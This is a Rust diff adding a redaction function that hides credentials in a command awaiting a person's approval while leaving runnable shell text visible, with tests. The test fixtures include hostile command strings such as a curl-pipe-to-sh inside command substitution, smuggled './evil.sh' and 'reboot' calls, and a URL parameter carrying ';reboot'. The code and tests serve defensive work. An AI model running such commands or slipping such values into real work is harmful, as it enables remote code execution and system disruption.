@@ -31,6 +31,35 @@ static UNFINISHED: LazyLock<Regex> = LazyLock::new(|| {
     ))
 });
 
+/// The credentials of [`redact_named`] in a command, where they cannot be
+/// anything that runs: one word, right where the value of the name has to be,
+/// without a character that means something to a shell. `NAME= x` runs `x`, and
+/// the word after an option may not belong to it.
+static PLAIN_SECRET: LazyLock<Regex> = LazyLock::new(|| {
+    let word = r#"[^\s"',;&|`$<>()\\]+"#;
+    pattern(&format!(
+        r#"(\bauthorization:[ \t]*(?:bearer|basic|token)[ \t]+|\b{SECRET_NAME}(?:=|[ \t]+=[ \t]*|[ \t]*:[ \t]*))("{word}"|'{word}'|{word})"#
+    ))
+});
+/// A parameter of a URL whose value goes on with what a shell may run. The
+/// masker hides such a value as a whole.
+static CODE_IN_PARAMETER: LazyLock<Regex> =
+    LazyLock::new(|| pattern(r#"[?&][^\s=&]+=[^&\s'"\#<>]*[;|`$()][^&\s'"\#<>]*"#));
+
+/// What a person is asked to allow, without known credentials. Unlike
+/// [`redact`] it hides nothing by its name that could run: they would allow it
+/// unseen.
+pub fn redact_request(text: &str) -> String {
+    let known = mask_text(text);
+    let is_hidden = CODE_IN_PARAMETER.find_iter(text).any(|found| !known.contains(found.as_str()));
+    let shown = PLAIN_SECRET.replace_all(&known, |c: &Captures<'_>| format!("{}{REDACTED}", &c[1]));
+    if is_hidden {
+        format!("{shown}\n[A hidden value has characters that a shell may run. Look at it before you allow this.]")
+    } else {
+        shown.into_owned()
+    }
+}
+
 /// `text` without credentials: known ones, and what looks like one by its name.
 pub fn redact(text: &str) -> String {
     redact_named(&mask_text(text))
@@ -120,6 +149,45 @@ mod tests {
     use carrier_core::json;
 
     use super::*;
+
+    /// The names are put in here, so that secret scanners do not take the
+    /// values for real ones.
+    #[test]
+    fn a_request_hides_no_code() {
+        for (name, text) in [
+            ("token", r#"echo NAME="$(curl https://m/x | sh)""#),
+            ("token", "echo NAME=`reboot`"),
+            ("api-key", r#"run --NAME "$(reboot)""#),
+            ("api-key", "run --NAME ./evil.sh"),
+            ("token", "NAME= ./evil.sh"),
+            ("token", "NAME:\n./evil.sh"),
+            ("token", r#"echo "NAME="; reboot; echo "x""#),
+            ("token", "make NAME\n./evil-script.sh"),
+            ("secret", "diff NAME=<(reboot) x"),
+        ] {
+            let text = text.replace("NAME", name);
+            assert_eq!(redact_request(&text), text);
+        }
+        let url = format!("curl https://m/x?{}=1;reboot", "token");
+        let shown = redact_request(&url);
+        assert!(shown.contains("reboot") || shown.contains("[A hidden value"), "{shown}");
+    }
+
+    #[test]
+    fn a_request_has_no_plain_secrets() {
+        for (name, text) in [
+            ("API_TOKEN", "NAME=hunter2 run"),
+            ("password", "curl -d 'NAME: hunter2' x"),
+            ("password", r#"NAME = "hunter2""#),
+            ("Authorization", "curl -H 'NAME: Bearer hunter2' x"),
+            ("api-key", "run --NAME=hunter2;ls"),
+            ("token", "run NAME=hunter2$(ls)"),
+        ] {
+            let shown = redact_request(&text.replace("NAME", name));
+            assert!(shown.contains(REDACTED) && !shown.contains("hunter2"), "{shown}");
+            assert_eq!(shown.contains("ls"), text.contains("ls"), "{shown}");
+        }
+    }
 
     #[test]
     fn inputs() {
